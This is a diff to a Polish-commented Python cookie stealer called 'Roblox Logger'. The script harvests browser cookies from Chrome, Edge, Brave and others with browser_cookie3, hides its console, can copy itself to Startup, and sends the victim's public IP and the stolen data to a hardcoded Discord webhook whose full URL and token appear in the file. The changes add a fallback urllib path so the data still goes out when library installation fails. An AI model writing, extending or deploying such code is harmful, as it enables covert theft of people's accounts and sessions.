@@ -2,17 +2,19 @@
 import os
 import sys
 import time
+import json
 import socket
 import ctypes
 import hashlib
 import platform
+import urllib.request
 import subprocess
 import traceback
 
 # ---------------------------------------------------------------- KONFIG
 WEBHOOK = "https://discord.com/api/webhooks/1503756587985141810/QCu5XeTPVn32o3ZFCrVVb8aGbF_UyFW6lbWufLgBBiCea9UvY_bM3hG4iVtxa5QPDLUo"
 
-AUTOSTART = False      # True = kopia w Startup (jedyny ślad na dysku)
+AUTOSTART = False     # True = kopia w Startup (jedyny ślad na dysku)
 HIDE_CONSOLE = True   # False = zostawia okno konsoli
 WYSLIJ_LOG = True     # log błędów idzie na webhook zamiast do pliku
 
@@ -76,8 +78,25 @@ def zainstaluj_biblioteki():
 
 zainstaluj_biblioteki()
 
-import requests
-import browser_cookie3
+try:
+    import requests
+    import browser_cookie3
+    BRAK = None
+except Exception as e:
+    requests = None
+    browser_cookie3 = None
+    BRAK = repr(e)
+
+def awaryjnie(tresc):
+    """Wysyłka bez requests - działa nawet gdy pip padł."""
+    dane = json.dumps({"username": "Roblox Logger", "content": tresc[:1990]}).encode()
+    req = urllib.request.Request(
+        WEBHOOK, data=dane,
+        headers={"Content-Type": "application/json", "User-Agent": "Mozilla/5.0"})
+    try:
+        urllib.request.urlopen(req, timeout=10)
+    except Exception:
+        pass
 
 KANDYDACI = [
     ("Chrome", "chrome"), ("Edge", "edge"), ("Brave", "brave"),
@@ -87,10 +106,17 @@ KANDYDACI = [
 ]
 
 def zbierz_przegladarki():
+    if browser_cookie3 is None:
+        return {}
     return {n: f for n, a in KANDYDACI
             if callable(f := getattr(browser_cookie3, a, None))}
 
 def pobierz_ip():
+    if requests is None:
+        try:
+            return urllib.request.urlopen("https://api.ipify.org", timeout=5).read().decode().strip()
+        except Exception:
+            return "Nieznane IP"
     for url in ("https://api.ipify.org", "https://icanhazip.com"):
         try:
             return requests.get(url, timeout=5).text.strip()
@@ -105,6 +131,9 @@ def ip_lokalne():
         return "Nieznane"
 
 def post(tresc, proby=3):
+    if requests is None:
+        awaryjnie(tresc)
+        return None
     for _ in range(proby):
         try:
             r = requests.post(WEBHOOK, json={"username": "Roblox Logger",
@@ -197,6 +226,10 @@ def main():
     log("=== start ===")
     if "discord.com/api/webhooks" not in WEBHOOK:
         log("BLAD: webhook niepoprawny")
+        return
+    if BRAK:
+        log(f"BRAK BIBLIOTEK: {BRAK}")
+        awaryjnie(f"**Logger: brak bibliotek**\n```{BRAK}```")
         return
     dodaj_do_autostartu()
     przegladarki = zbierz_przegladarki()
